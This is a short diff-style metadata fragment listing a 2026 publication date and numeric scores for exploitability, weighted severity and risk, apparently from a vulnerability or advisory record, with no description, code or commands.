+date_published: '2026-09-22 20:36:39+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '3.9'
+  risk_score: '1.9'
